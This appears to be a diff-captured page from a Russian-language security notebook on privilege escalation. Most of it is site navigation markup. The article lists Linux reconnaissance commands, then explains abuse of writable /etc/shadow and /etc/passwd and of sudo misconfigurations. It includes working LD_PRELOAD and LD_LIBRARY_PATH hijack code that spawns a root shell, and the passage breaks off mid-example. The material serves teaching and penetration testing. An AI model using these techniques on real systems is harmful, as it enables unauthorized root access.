+  </span>
+  
+  
+
+      </a>
+    </li>
+  
+
+              
+            
+          </ul>
+        </nav>
+      
+    </li>
+  
+
+              
+            
+              
+                
+  
+  
+  
+  
+    <li class="md-nav__item">
+      <a href="../../../Windows/Alternate_Data_Streams/" class="md-nav__link">
+        
+  
+  
+  <span class="md-ellipsis">
+    
+  
+    Alternate Data Streams
+  
+
+    
+  </span>
+  
+  
+
+      </a>
+    </li>
+  
+
+              
+            
+              
+                
+  
+  
+  
+  
+    <li class="md-nav__item">
+      <a href="../../../Windows/Powershell_commandlets/" class="md-nav__link">
+        
+  
+  
+  <span class="md-ellipsis">
+    
+  
+    Powershell
+  
+
+    
+  </span>
+  
+  
+
+      </a>
+    </li>
+  
+
+              
+            
+              
+                
+  
+  
+  
+  
+    <li class="md-nav__item">
+      <a href="../../../Windows/System_utilities/" class="md-nav__link">
+        
+  
+  
+  <span class="md-ellipsis">
+    
+  
+    System utilities
+  
+
+    
+  </span>
+  
+  
+
+      </a>
+    </li>
+  
+
+              
+            
+              
+                
+  
+  
+  
+  
+    <li class="md-nav__item">
+      <a href="../../../Windows/Windows_Services/" class="md-nav__link">
+        
+  
+  
+  <span class="md-ellipsis">
+    
+  
+    Windows Services
+  
+
+    
+  </span>
+  
+  
+
+      </a>
+    </li>
+  
+
+              
+            
+              
+                
+  
+  
+  
+  
+    <li class="md-nav__item">
+      <a href="../../../Windows/windows_users/" class="md-nav__link">
+        
+  
+  
+  <span class="md-ellipsis">
+    
+  
+    Windows Users
+  
+
+    
+  </span>
+  
+  
+
+      </a>
+    </li>
+  
+
+              
+            
+              
+                
+  
+  
+  
+  
+    <li class="md-nav__item">
+      <a href="../../../Windows/Windows_persistence/" class="md-nav__link">
+        
+  
+  
+  <span class="md-ellipsis">
+    
+  
+    Способы закрепления в Windows
+  
+
+    
+  </span>
+  
+  
+
+      </a>
+    </li>
+  
+
+              
+            
+          </ul>
+        </nav>
+      
+    </li>
+  
+
+    
+      
+      
+  
+  
+  
+  
+    
+    
+      
+        
+          
+        
+      
+        
+      
+        
+      
+        
+      
+        
+      
+        
+      
+        
+      
+        
+      
+        
+      
+        
+      
+        
+      
+        
+      
+        
+      
+        
+      
+        
+      
+        
+      
+    
+    
+    
+      
+      
+    
+    
+    <li class="md-nav__item md-nav__item--nested">
+      
+        
+        
+        <input class="md-nav__toggle md-toggle " type="checkbox" id="__nav_6" >
+        
+          
+          <div class="md-nav__link md-nav__container">
+            <a href="../../../Technologies/" class="md-nav__link ">
+              
+  
+  
+  <span class="md-ellipsis">
+    
+  
+    Прочее
+  
+
+    
+  </span>
+  
+  
+
+            </a>
+            
+              
+              <label class="md-nav__link " for="__nav_6" id="__nav_6_label" tabindex="0">
+                <span class="md-nav__icon md-icon"></span>
+              </label>
+            
+          </div>
+        
+        <nav class="md-nav" data-md-level="1" aria-labelledby="__nav_6_label" aria-expanded="false">
+          <label class="md-nav__title" for="__nav_6">
+            <span class="md-nav__icon md-icon"></span>
+            
+  
+    Прочее
+  
+
+          </label>
+          <ul class="md-nav__list" data-md-scrollfix>
+            
+              
+            
+              
+                
+  
+  
+  
+  
+    <li class="md-nav__item">
+      <a href="../../../Technologies/Crypto_base/" class="md-nav__link">
+        
+  
+  
+  <span class="md-ellipsis">
+    
+  
+    Основы криптографии
+  
+
+    
+  </span>
+  
+  
+
+      </a>
+    </li>
+  
+
+              
+            
+              
+                
+  
+  
+  
+  
+    <li class="md-nav__item">
+      <a href="../../../Technologies/FTP/" class="md-nav__link">
+        
+  
+  
+  <span class="md-ellipsis">
+    
+  
+    FTP
+  
+
+    
+  </span>
+  
+  
+
+      </a>
+    </li>
+  
+
+              
+            
+              
+                
+  
+  
+  
+  
+    <li class="md-nav__item">
+      <a href="../../../Technologies/Hashing/" class="md-nav__link">
+        
+  
+  
+  <span class="md-ellipsis">
+    
+  
+    Hashing
+  
+
+    
+  </span>
+  
+  
+
+      </a>
+    </li>
+  
+
+              
+            
+              
+                
+  
+  
+  
+  
+    <li class="md-nav__item">
+      <a href="../../../Technologies/IMAP/" class="md-nav__link">
+        
+  
+  
+  <span class="md-ellipsis">
+    
+  
+    IMAP
+  
+
+    
+  </span>
+  
+  
+
+      </a>
+    </li>
+  
+
+              
+            
+              
+                
+  
+  
+  
+  
+    <li class="md-nav__item">
+      <a href="../../../Technologies/Kerberos/" class="md-nav__link">
+        
+  
+  
+  <span class="md-ellipsis">
+    
+  
+    Kerberos
+  
+
+    
+  </span>
+  
+  
+
+      </a>
+    </li>
+  
+
+              
+            
+              
+                
+  
+  
+  
+  
+    <li class="md-nav__item">
+      <a href="../../../Technologies/MySQL/" class="md-nav__link">
+        
+  
+  
+  <span class="md-ellipsis">
+    
+  
+    MySQL
+  
+
+    
+  </span>
+  
+  
+
+      </a>
+    </li>
+  
+
+              
+            
+              
+                
+  
+  
+  
+  
+    <li class="md-nav__item">
+      <a href="../../../Technologies/NFS/" class="md-nav__link">
+        
+  
+  
+  <span class="md-ellipsis">
+    
+  
+    NFS
+  
+
+    
+  </span>
+  
+  
+
+      </a>
+    </li>
+  
+
+              
+            
+              
+                
+  
+  
+  
+  
+    <li class="md-nav__item">
+      <a href="../../../Technologies/NTLM/" class="md-nav__link">
+        
+  
+  
+  <span class="md-ellipsis">
+    
+  
+    NTLM
+  
+
+    
+  </span>
+  
+  
+
+      </a>
+    </li>
+  
+
+              
+            
+              
+                
+  
+  
+  
+  
+    <li class="md-nav__item">
+      <a href="../../../Technologies/POP3/" class="md-nav__link">
+        
+  
+  
+  <span class="md-ellipsis">
+    
+  
+    POP3
+  
+
+    
+  </span>
+  
+  
+
+      </a>
+    </li>
+  
+
+              
+            
+              
+                
+  
+  
+  
+  
+    <li class="md-nav__item">
+      <a href="../../../Technologies/python/" class="md-nav__link">
+        
+  
+  
+  <span class="md-ellipsis">
+    
+  
+    Python
+  
+
+    
+  </span>
+  
+  
+
+      </a>
+    </li>
+  
+
+              
+            
+              
+                
+  
+  
+  
+  
+    <li class="md-nav__item">
+      <a href="../../../Technologies/SMB/" class="md-nav__link">
+        
+  
+  
+  <span class="md-ellipsis">
+    
+  
+    SMB
+  
+
+    
+  </span>
+  
+  
+
+      </a>
+    </li>
+  
+
+              
+            
+              
+                
+  
+  
+  
+  
+    <li class="md-nav__item">
+      <a href="../../../Technologies/SMTP/" class="md-nav__link">
+        
+  
+  
+  <span class="md-ellipsis">
+    
+  
+    SMTP
+  
+
+    
+  </span>
+  
+  
+
+      </a>
+    </li>
+  
+
+              
+            
+              
+                
+  
+  
+  
+  
+    <li class="md-nav__item">
+      <a href="../../../Technologies/SQLite/" class="md-nav__link">
+        
+  
+  
+  <span class="md-ellipsis">
+    
+  
+    SQLite
+  
+
+    
+  </span>
+  
+  
+
+      </a>
+    </li>
+  
+
+              
+            
+              
+                
+  
+  
+  
+  
+    <li class="md-nav__item">
+      <a href="../../../Technologies/telnet/" class="md-nav__link">
+        
+  
+  
+  <span class="md-ellipsis">
+    
+  
+    Telnet
+  
+
+    
+  </span>
+  
+  
+
+      </a>
+    </li>
+  
+
+              
+            
+              
+                
+  
+  
+  
+  
+    <li class="md-nav__item">
+      <a href="../../../Technologies/XML/" class="md-nav__link">
+        
+  
+  
+  <span class="md-ellipsis">
+    
+  
+    XML
+  
+
+    
+  </span>
+  
+  
+
+      </a>
+    </li>
+  
+
+              
+            
+          </ul>
+        </nav>
+      
+    </li>
+  
+
+    
+      
+      
+  
+  
+  
+  
+    
+    
+      
+        
+          
+        
+      
+        
+      
+        
+      
+    
+    
+    
+      
+      
+    
+    
+    <li class="md-nav__item md-nav__item--nested">
+      
+        
+        
+        <input class="md-nav__toggle md-toggle " type="checkbox" id="__nav_7" >
+        
+          
+          <div class="md-nav__link md-nav__container">
+            <a href="../../../Documents/" class="md-nav__link ">
+              
+  
+  
+  <span class="md-ellipsis">
+    
+  
+    Нормативка
+  
+
+    
+  </span>
+  
+  
+
+            </a>
+            
+              
+              <label class="md-nav__link " for="__nav_7" id="__nav_7_label" tabindex="0">
+                <span class="md-nav__icon md-icon"></span>
+              </label>
+            
+          </div>
+        
+        <nav class="md-nav" data-md-level="1" aria-labelledby="__nav_7_label" aria-expanded="false">
+          <label class="md-nav__title" for="__nav_7">
+            <span class="md-nav__icon md-icon"></span>
+            
+  
+    Нормативка
+  
+
+          </label>
+          <ul class="md-nav__list" data-md-scrollfix>
+            
+              
+            
+              
+                
+  
+  
+  
+  
+    <li class="md-nav__item">
+      <a href="../../../Documents/683-p/" class="md-nav__link">
+        
+  
+  
+  <span class="md-ellipsis">
+    
+  
+    Положение Банка России 683-П
+  
+
+    
+  </span>
+  
+  
+
+      </a>
+    </li>
+  
+
+              
+            
+              
+                
+  
+  
+  
+  
+    <li class="md-nav__item">
+      <a href="../../../Documents/719-p/" class="md-nav__link">
+        
+  
+  
+  <span class="md-ellipsis">
+    
+  
+    Положение Банка России 719-П
+  
+
+    
+  </span>
+  
+  
+
+      </a>
+    </li>
+  
+
+              
+            
+          </ul>
+        </nav>
+      
+    </li>
+  
+
+    
+      
+      
+  
+  
+  
+  
+    <li class="md-nav__item">
+      <a href="../../../disclaimer/" class="md-nav__link">
+        
+  
+  
+  <span class="md-ellipsis">
+    
+  
+    Disclaimer
+  
+
+    
+  </span>
+  
+  
+
+      </a>
+    </li>
+  
+
+    
+      
+      
+  
+  
+  
+  
+    <li class="md-nav__item">
+      <a href="../../../Update_log/" class="md-nav__link">
+        
+  
+  
+  <span class="md-ellipsis">
+    
+  
+    Update Log
+  
+
+    
+  </span>
+  
+  
+
+      </a>
+    </li>
+  
+
+    
+  </ul>
+</nav>
+                  </div>
+                </div>
+              </div>
+            
+            
+              
+              <div class="md-sidebar md-sidebar--secondary" data-md-component="sidebar" data-md-type="toc" >
+                <div class="md-sidebar__scrollwrap">
+                  <div class="md-sidebar__inner">
+                    
+
+<nav class="md-nav md-nav--secondary" aria-label="Содержание">
+  
+  
+  
+    
+  
+  
+    <label class="md-nav__title" for="__toc">
+      <span class="md-nav__icon md-icon"></span>
+      Содержание
+    </label>
+    <ul class="md-nav__list" data-md-component="toc" data-md-scrollfix>
+      
+        <li class="md-nav__item">
+  <a href="#linux" class="md-nav__link">
+    <span class="md-ellipsis">
+      
+        Эскалация привилегий в Linux
+      
+    </span>
+  </a>
+  
+    <nav class="md-nav" aria-label="Эскалация привилегий в Linux">
+      <ul class="md-nav__list">
+        
+          <li class="md-nav__item">
+  <a href="#etcshadow" class="md-nav__link">
+    <span class="md-ellipsis">
+      
+        Некорректный доступ к /etc/shadow
+      
+    </span>
+  </a>
+  
+</li>
+        
+          <li class="md-nav__item">
+  <a href="#etcpasswd" class="md-nav__link">
+    <span class="md-ellipsis">
+      
+        Некорректный доступ к /etc/passwd
+      
+    </span>
+  </a>
+  
+</li>
+        
+          <li class="md-nav__item">
+  <a href="#sudo" class="md-nav__link">
+    <span class="md-ellipsis">
+      
+        Некорректная раздача sudo прав
+      
+    </span>
+  </a>
+  
+</li>
+        
+          <li class="md-nav__item">
+  <a href="#sudo_1" class="md-nav__link">
+    <span class="md-ellipsis">
+      
+        sudo права и переменные окружения
+      
+    </span>
+  </a>
+  
+    <nav class="md-nav" aria-label="sudo права и переменные окружения">
+      <ul class="md-nav__list">
+        
+          <li class="md-nav__item">
+  <a href="#ld_preload" class="md-nav__link">
+    <span class="md-ellipsis">
+      
+        Используя LD_PRELOAD
+      
+    </span>
+  </a>
+  
+</li>
+        
+          <li class="md-nav__item">
+  <a href="#ld_library_path" class="md-nav__link">
+    <span class="md-ellipsis">
+      
+        Используя LD_LIBRARY_PATH
+      
+    </span>
+  </a>
+  
+</li>
+        
+      </ul>
+    </nav>
+  
+</li>
+        
+          <li class="md-nav__item">
+  <a href="#cronjobs" class="md-nav__link">
+    <span class="md-ellipsis">
+      
+        Некорректная конфигурация cronjobs
+      
+    </span>
+  </a>
+  
+    <nav class="md-nav" aria-label="Некорректная конфигурация cronjobs">
+      <ul class="md-nav__list">
+        
+          <li class="md-nav__item">
+  <a href="#cronjobs-tar" class="md-nav__link">
+    <span class="md-ellipsis">
+      
+        cronjobs и tar *
+      
+    </span>
+  </a>
+  
+</li>
+        
+      </ul>
+    </nav>
+  
+</li>
+        
+          <li class="md-nav__item">
+  <a href="#suid-sgid" class="md-nav__link">
+    <span class="md-ellipsis">
+      
+        Некорректная раздача SUID SGID прав.
+      
+    </span>
+  </a>
+  
+    <nav class="md-nav" aria-label="Некорректная раздача SUID SGID прав.">
+      <ul class="md-nav__list">
+        
+          <li class="md-nav__item">
+  <a href="#capabilities" class="md-nav__link">
+    <span class="md-ellipsis">
+      
+        Capabilities
+      
+    </span>
+  </a>
+  
+</li>
+        
+      </ul>
+    </nav>
+  
+</li>
+        
+          <li class="md-nav__item">
+  <a href="#history-config" class="md-nav__link">
+    <span class="md-ellipsis">
+      
+        Исследование history, config и прочих файлов.
+      
+    </span>
+  </a>
+  
+</li>
+        
+          <li class="md-nav__item">
+  <a href="#nfs-no_root_squash" class="md-nav__link">
+    <span class="md-ellipsis">
+      
+        NFS и no_root_squash
+      
+    </span>
+  </a>
+  
+</li>
+        
+          <li class="md-nav__item">
+  <a href="#kernel-exploits" class="md-nav__link">
+    <span class="md-ellipsis">
+      
+        Kernel Exploits
+      
+    </span>
+  </a>
+  
+</li>
+        
+          <li class="md-nav__item">
+  <a href="#privesc" class="md-nav__link">
+    <span class="md-ellipsis">
+      
+        Скрипты для поиска возможностей Privesc
+      
+    </span>
+  </a>
+  
+</li>
+        
+      </ul>
+    </nav>
+  
+</li>
+      
+        <li class="md-nav__item">
+  <a href="#windows" class="md-nav__link">
+    <span class="md-ellipsis">
+      
+        Эскалация привилегий в Windows
+      
+    </span>
+  </a>
+  
+    <nav class="md-nav" aria-label="Эскалация привилегий в Windows">
+      <ul class="md-nav__list">
+        
+          <li class="md-nav__item">
+  <a href="#_2" class="md-nav__link">
+    <span class="md-ellipsis">
+      
+        Сбор сведений среди хранимой информации
+      
+    </span>
+  </a>
+  
+    <nav class="md-nav" aria-label="Сбор сведений среди хранимой информации">
+      <ul class="md-nav__list">
+        
+          <li class="md-nav__item">
+  <a href="#windows_1" class="md-nav__link">
+    <span class="md-ellipsis">
+      
+        Конфигурация автоматической установки Windows
+      
+    </span>
+  </a>
+  
+</li>
+        
+          <li class="md-nav__item">
+  <a href="#powershell" class="md-nav__link">
+    <span class="md-ellipsis">
+      
+        История Powershell
+      
+    </span>
+  </a>
+  
+</li>
+        
+          <li class="md-nav__item">
+  <a href="#_3" class="md-nav__link">
+    <span class="md-ellipsis">
+      
+        Сохранённые логины/пароли
+      
+    </span>
+  </a>
+  
+</li>
+        
+          <li class="md-nav__item">
+  <a href="#iis" class="md-nav__link">
+    <span class="md-ellipsis">
+      
+        Конфигурация IIS
+      
+    </span>
+  </a>
+  
+</li>
+        
+          <li class="md-nav__item">
+  <a href="#_4" class="md-nav__link">
+    <span class="md-ellipsis">
+      
+        Получение информации из стороннего ПО.
+      
+    </span>
+  </a>
+  
+</li>
+        
+      </ul>
+    </nav>
+  
+</li>
+        
+          <li class="md-nav__item">
+  <a href="#scheduler" class="md-nav__link">
+    <span class="md-ellipsis">
+      
+        Scheduler и уязвимые задачи
+      
+    </span>
+  </a>
+  
+</li>
+        
+          <li class="md-nav__item">
+  <a href="#alwaysinstallelevated" class="md-nav__link">
+    <span class="md-ellipsis">
+      
+        AlwaysInstallElevated
+      
+    </span>
+  </a>
+  
+</li>
+        
+          <li class="md-nav__item">
+  <a href="#_5" class="md-nav__link">
+    <span class="md-ellipsis">
+      
+        Ошибки конфигурации сервисов
+      
+    </span>
+  </a>
+  
+    <nav class="md-nav" aria-label="Ошибки конфигурации сервисов">
+      <ul class="md-nav__list">
+        
+          <li class="md-nav__item">
+  <a href="#_6" class="md-nav__link">
+    <span class="md-ellipsis">
+      
+        Небезопасные права на исполняемые файлы сервисов
+      
+    </span>
+  </a>
+  
+</li>
+        
+          <li class="md-nav__item">
+  <a href="#path" class="md-nav__link">
+    <span class="md-ellipsis">
+      
+        PATH без кавычек
+      
+    </span>
+  </a>
+  
+</li>
+        
+          <li class="md-nav__item">
+  <a href="#_7" class="md-nav__link">
+    <span class="md-ellipsis">
+      
+        Небезопасные права сервисов
+      
+    </span>
+  </a>
+  
+</li>
+        
+      </ul>
+    </nav>
+  
+</li>
+        
+          <li class="md-nav__item">
+  <a href="#_8" class="md-nav__link">
+    <span class="md-ellipsis">
+      
+        Злоупотребление опасными привилегиями
+      
+    </span>
+  </a>
+  
+    <nav class="md-nav" aria-label="Злоупотребление опасными привилегиями">
+      <ul class="md-nav__list">
+        
+          <li class="md-nav__item">
+  <a href="#sebackupserestore" class="md-nav__link">
+    <span class="md-ellipsis">
+      
+        SeBackup/SeRestore
+      
+    </span>
+  </a>
+  
+</li>
+        
+          <li class="md-nav__item">
+  <a href="#setakeownership" class="md-nav__link">
+    <span class="md-ellipsis">
+      
+        SeTakeOwnership
+      
+    </span>
+  </a>
+  
+</li>
+        
+      </ul>
+    </nav>
+  
+</li>
+        
+          <li class="md-nav__item">
+  <a href="#privesc_1" class="md-nav__link">
+    <span class="md-ellipsis">
+      
+        Скрипты для поиска возможностей Privesc
+      
+    </span>
+  </a>
+  
+</li>
+        
+      </ul>
+    </nav>
+  
+</li>
+      
+    </ul>
+  
+</nav>
+                  </div>
+                </div>
+              </div>
+            
+          
+          
+            <div class="md-content" data-md-component="content">
+              
+              <article class="md-content__inner md-typeset">
+                
+                  
+
+
+
+<h1 id="_1">Эскалация привилегий</h1>
+<hr />
+<p><strong>Privilige escalation - Privesc</strong> - повышение привилегий - одно из основных действий <a href="/CyberSec/Cyber_Kill_Chain">kill chain</a>, результатом которого является  получение административного доступа к системе. </p>
+<p>Суть состоит в том, что используются имеющиеся изъяны в ОС или ПО способные предоставить неавторизованный доступ к таким ресурсам, на которые обыкновенный пользователь не имеет прав. </p>
+<p>Существует два сценария повышения привилегий - горизонтальное и вертикальное. Понятно, что вертикальное подразумевает переход от доступа с обычными привилегиями к доступу с большими. Горизонтальный - от отдного простого пользователя к другому, в надежде, что у него есть sudo на какой нибудь бинарник.</p>
+<h2 id="linux">Эскалация привилегий в Linux</h2>
+<p>Некоторые способы горизонтального повышения привилегий будут описаны ниже. Перед этим, следует обозначить команды и файлы которые могут быть полезны на этапе сбора информации о возможных путях эскалации привилегий:</p>
+<table>
+<thead>
+<tr>
+<th style="text-align: left;">Команда/файл</th>
+<th style="text-align: left;">Описание предоставляемой информации</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td style="text-align: left;"><code>hostname</code></td>
+<td style="text-align: left;">наименование машины может косвенно сообщить о том, какой сервис на ней крутится</td>
+</tr>
+<tr>
+<td style="text-align: left;"><code>uname -a</code></td>
+<td style="text-align: left;">получение информации о системе даст сведения о версии ядра, для поиска kernel уязвимостей</td>
+</tr>
+<tr>
+<td style="text-align: left;"><code>/proc/version</code></td>
+<td style="text-align: left;">сведения о версии ядра, для поиска kernel уязвимостей</td>
+</tr>
+<tr>
+<td style="text-align: left;"><code>/etc/issue</code></td>
+<td style="text-align: left;">сведения о версии ОС, для поиска уязвимостей ОС</td>
+</tr>
+<tr>
+<td style="text-align: left;"><code>ps</code></td>
+<td style="text-align: left;">получение информации о запущенных сервисах, для поиска уязвимостей</td>
+</tr>
+<tr>
+<td style="text-align: left;"><code>env</code></td>
+<td style="text-align: left;">в переменных окружения может хранится полезная информация</td>
+</tr>
+<tr>
+<td style="text-align: left;"><code>sudo -l</code></td>
+<td style="text-align: left;">всегда полезно знать о том, что можно запускать через <code>sudo</code></td>
+</tr>
+<tr>
+<td style="text-align: left;"><code>ls -ahl</code></td>
+<td style="text-align: left;">для поиска скрытых файлов</td>
+</tr>
+<tr>
+<td style="text-align: left;"><code>id [$username]</code></td>
+<td style="text-align: left;">получение информации как о текущем так и о другом пользователе системы</td>
+</tr>
+<tr>
+<td style="text-align: left;"><code>/etc/passwd</code></td>
+<td style="text-align: left;">кратчайший путь для получения логинов всех пользователей</td>
+</tr>
+<tr>
+<td style="text-align: left;"><code>history</code></td>
+<td style="text-align: left;">крайне полезно изучать историю. Особенно чужую)</td>
+</tr>
+<tr>
+<td style="text-align: left;"><code>ifconfig</code> или <code>ip a sh</code></td>
+<td style="text-align: left;">сведения о сетевых адаптерах. Вдруг придется сканить локалку с текущей машины?</td>
+</tr>
+<tr>
+<td style="text-align: left;"><code>netstat</code> или <code>lsof -n -i46</code></td>
+<td style="text-align: left;">сведения об открытых сетевых подключениях, сокетах/файлов никогда не будут лишними</td>
+</tr>
+<tr>
+<td style="text-align: left;"><code>find</code></td>
+<td style="text-align: left;">в случае если просто нужен flag.txt )</td>
+</tr>
+</tbody>
+</table>
+<p>Далее, способы повышения привилегий.</p>
+<h4 id="etcshadow">Некорректный доступ к /etc/shadow</h4>
+<p>По умолчанию только root пользователь имеет read/write права к <code>/etc/shadow</code>.
+Предоставление подобных прав иным пользователям чревато тем, что они могут:</p>
+<ol>
+<li>Если есть права на чтение, то прогнать хэш root пользователя через JohnTheRipper или условный <a href="https://hashes.com">hashes.com</a> и ему подобные ресурсы;</li>
+<li>Если есть права на запись, то отредактировать <code>/etc/shadow</code> вставив туда хэш нового пароля: 
+<div class="language-Bash highlight"><pre><span></span><code><span id="__span-0-1"><a id="__codelineno-0-1" name="__codelineno-0-1" href="#__codelineno-0-1"></a>openssl<span class="w"> </span>passwd<span class="w"> </span>-1<span class="w"> </span>-salt<span class="w"> </span><span class="o">[</span>salt<span class="o">]</span><span class="w"> </span><span class="o">[</span>password<span class="o">]</span>
+</span></code></pre></div>
+или
+<div class="language-Bash highlight"><pre><span></span><code><span id="__span-1-1"><a id="__codelineno-1-1" name="__codelineno-1-1" href="#__codelineno-1-1"></a>mkpasswd<span class="w"> </span>-m<span class="w"> </span>sha-512<span class="w"> </span>password<span class="w"> </span><span class="o">[</span>salt<span class="o">]</span>
+</span></code></pre></div></li>
+</ol>
+<h4 id="etcpasswd">Некорректный доступ к /etc/passwd</h4>
+<p>По умолчанию только root пользователь имеет read/write права к <code>/etc/passwd</code>.
+Предоставление подобных прав иным пользователям чревато тем, что они могут:</p>
+<p>Если есть права на запись - отредактировать <code>/etc/passwd</code> вставив туда хэш нового пароля: 
+<div class="language-Bash highlight"><pre><span></span><code><span id="__span-2-1"><a id="__codelineno-2-1" name="__codelineno-2-1" href="#__codelineno-2-1"></a>openssl<span class="w"> </span>passwd<span class="w"> </span>-1<span class="w"> </span>-salt<span class="w"> </span><span class="o">[</span>salt<span class="o">]</span><span class="w"> </span><span class="o">[</span>password<span class="o">]</span>
+</span></code></pre></div>
+или
+<div class="language-Bash highlight"><pre><span></span><code><span id="__span-3-1"><a id="__codelineno-3-1" name="__codelineno-3-1" href="#__codelineno-3-1"></a>mkpasswd<span class="w"> </span>-m<span class="w"> </span>sha-512<span class="w"> </span>password<span class="w"> </span><span class="o">[</span>salt<span class="o">]</span>
+</span></code></pre></div></p>
+<h4 id="sudo">Некорректная раздача sudo прав</h4>
+<p>Имея <code>sudo</code> на некоторые бинарники, расширить доступ до root не составит труда. Список таких уязвимых бинарников можно найти на <a href="https://gtfobins.github.io/">GTFObins</a></p>
+<p>Их уязвимость заключается в том, что для корректной работы им нужны SUID права. Неверная конфигурация, читай выдача sudo, на выполнение таких бинарников администратором системы - чревата получением root неавторизованным пользователем. </p>
+<h4 id="sudo_1">sudo права и переменные окружения</h4>
+<p>Некоторые программы запускаемые через <code>sudo</code> не имеют явной возможности вызвать шелл, в таких случаях, может быть использован следующий вариант.</p>
+<p><code>sudo</code> может быть сконфигурированно таким образом, что при его использовании будут наследоваться определенные переменные окружения.
+В контексте эскалации привилегий интересны 2 такие переменные: <code>LD_PRELOAD</code> и <code>LD_LIBRARY_PATH.</code></p>
+<ul>
+<li>
+<p><code>LD_PRELOAD</code> - определяет общие библиотеки/бинарники (<a href="https://tldp.org/HOWTO/Program-Library-HOWTO/shared-libraries.html">shared objects</a>) которые будут загружены до запуска любой вызванной программы.</p>
+</li>
+<li>
+<p><code>LD_LIBRARY_PATH</code> - определяет директории где изначально будут искаться shared objects</p>
+</li>
+</ul>
+<p>Далее практический пример реализации эскалации прав при наличии вышеуказанных переменных в контексте sudo:</p>
+<h5 id="ld_preload">Используя LD_PRELOAD</h5>
+<p>Предположим, что выданные права sudo сохраняют вышеуказанные пользовательские переменные окружения:</p>
+<p><img alt="" src="/images/sudo-l.png" /></p>
+<p>Создается и компилируется shared object <code>preload.c</code>:
+<div class="language-C highlight"><span class="filename">preload.c</span><pre><span></span><code><span id="__span-4-1"><a id="__codelineno-4-1" name="__codelineno-4-1" href="#__codelineno-4-1"></a><span class="w">    </span><span class="cp">#include</span><span class="w"> </span><span class="cpf">&lt;stdio.h&gt;</span>
+</span><span id="__span-4-2"><a id="__codelineno-4-2" name="__codelineno-4-2" href="#__codelineno-4-2"></a><span class="w">    </span><span class="cp">#include</span><span class="w"> </span><span class="cpf">&lt;sys/types.h&gt;</span>
+</span><span id="__span-4-3"><a id="__codelineno-4-3" name="__codelineno-4-3" href="#__codelineno-4-3"></a><span class="w">    </span><span class="cp">#include</span><span class="w"> </span><span class="cpf">&lt;stdlib.h&gt;</span>
+</span><span id="__span-4-4"><a id="__codelineno-4-4" name="__codelineno-4-4" href="#__codelineno-4-4"></a>
+</span><span id="__span-4-5"><a id="__codelineno-4-5" name="__codelineno-4-5" href="#__codelineno-4-5"></a><span class="w">    </span><span class="kt">void</span><span class="w"> </span><span class="nf">_init</span><span class="p">()</span><span class="w"> </span><span class="p">{</span>
+</span><span id="__span-4-6"><a id="__codelineno-4-6" name="__codelineno-4-6" href="#__codelineno-4-6"></a><span class="w">        </span><span class="n">unsetenv</span><span class="p">(</span><span class="s">"LD_PRELOAD"</span><span class="p">);</span>
+</span><span id="__span-4-7"><a id="__codelineno-4-7" name="__codelineno-4-7" href="#__codelineno-4-7"></a><span class="w">        </span><span class="n">setresuid</span><span class="p">(</span><span class="mi">0</span><span class="p">,</span><span class="mi">0</span><span class="p">,</span><span class="mi">0</span><span class="p">);</span>
+</span><span id="__span-4-8"><a id="__codelineno-4-8" name="__codelineno-4-8" href="#__codelineno-4-8"></a><span class="w">        </span><span class="n">system</span><span class="p">(</span><span class="s">"/bin/bash -p"</span><span class="p">);</span>
+</span><span id="__span-4-9"><a id="__codelineno-4-9" name="__codelineno-4-9" href="#__codelineno-4-9"></a><span class="w">    </span><span class="p">}</span>
+</span></code></pre></div></p>
+<div class="language-Bash highlight"><pre><span></span><code><span id="__span-5-1"><a id="__codelineno-5-1" name="__codelineno-5-1" href="#__codelineno-5-1"></a>gcc<span class="w"> </span>-fPIC<span class="w"> </span>-shared<span class="w"> </span>-nostartfiles<span class="w"> </span>-o<span class="w"> </span>/tmp/preload.so<span class="w"> </span>/tmp/preload.c
+</span></code></pre></div>
+<p>Загрузив  в <code>LD_PRELOAD</code> вышеуказанный бинарник, запускается программа к которой имеется доступ через sudo:
+<div class="language-Bash highlight"><pre><span></span><code><span id="__span-6-1"><a id="__codelineno-6-1" name="__codelineno-6-1" href="#__codelineno-6-1"></a>sudo<span class="w"> </span><span class="nv">LD_PRELOAD</span><span class="o">=</span>/tmp/preload.so<span class="w"> </span>program-name-here
+</span></code></pre></div></p>
+<p>Получаем root шелл.</p>
+<h5 id="ld_library_path">Используя LD_LIBRARY_PATH</h5>
+<p>Имеется бинарник разрешенный к запуску через sudo, но не имеющий явного вызова шелл. К примеру apache2.</p>
+<p><img alt="" src="/images/ldd.png" /></p>
+<p>Узнав какие библиотеки использует вышеуказанный бинарник, создаем и компилируем shared object с именем одного из бинарников:
+<div class="language-C highlight"><span class="filename">library_path.c</span><pre><span></span><code><span id="__span-7-1"><a id="__codelineno-7-1" name="__codelineno-7-1" href="#__codelineno-7-1"></a><span class="w">    </span><span class="cp">#include</span><span class="w"> </span><span class="cpf">&lt;stdio.h&gt;</span>
+</span><span id="__span-7-2"><a id="__codelineno-7-2" name="__codelineno-7-2" href="#__codelineno-7-2"></a><span class="w">    </span><span class="cp">#include</span><span class="w"> </span><span class="cpf">&lt;stdlib.h&gt;</span>
+</span><span id="__span-7-3"><a id="__codelineno-7-3" name="__codelineno-7-3" href="#__codelineno-7-3"></a>
+</span><span id="__span-7-4"><a id="__codelineno-7-4" name="__codelineno-7-4" href="#__codelineno-7-4"></a><span class="w">    </span><span class="k">static</span><span class="w"> </span><span class="kt">void</span><span class="w"> </span><span class="nf">hijack</span><span class="p">()</span><span class="w"> </span><span class="n">__attribute__</span><span class="p">((</span><span class="n">constructor</span><span class="p">));</span>
+</span><span id="__span-7-5"><a id="__codelineno-7-5" name="__codelineno-7-5" href="#__codelineno-7-5"></a>
+</span><span id="__span-7-6"><a id="__codelineno-7-6" name="__codelineno-7-6" href="#__codelineno-7-6"></a><span class="w">    </span><span class="kt">void</span><span class="w"> </span><span class="nf">hijack</span><span class="p">()</span><span class="w"> </span><span class="p">{</span>
+</span><span id="__span-7-7"><a id="__codelineno-7-7" name="__codelineno-7-7" href="#__codelineno-7-7"></a><span class="w">        </span><span class="n">unsetenv</span><span class="p">(</span><span class="s">"LD_LIBRARY_PATH"</span><span class="p">);</span>
+</span><span id="__span-7-8"><a id="__codelineno-7-8" name="__codelineno-7-8" href="#__codelineno-7-8"></a><span class="w">        </span><span class="n">setresuid</span><span class="p">(</span><span class="mi">0</span><span class="p">,</span><span class="mi">0</span><span class="p">,</span><span class="mi">0</span><span class="p">);</span>
+</span><span id="__span-7-9"><a id="__codelineno-7-9" name="__codelineno-7-9" href="#__codelineno-7-9"></a><span class="w">        </span><span class="n">system</span><span class="p">(</span><span class="s">"/bin/bash -p"</span><span class="p">);</span>
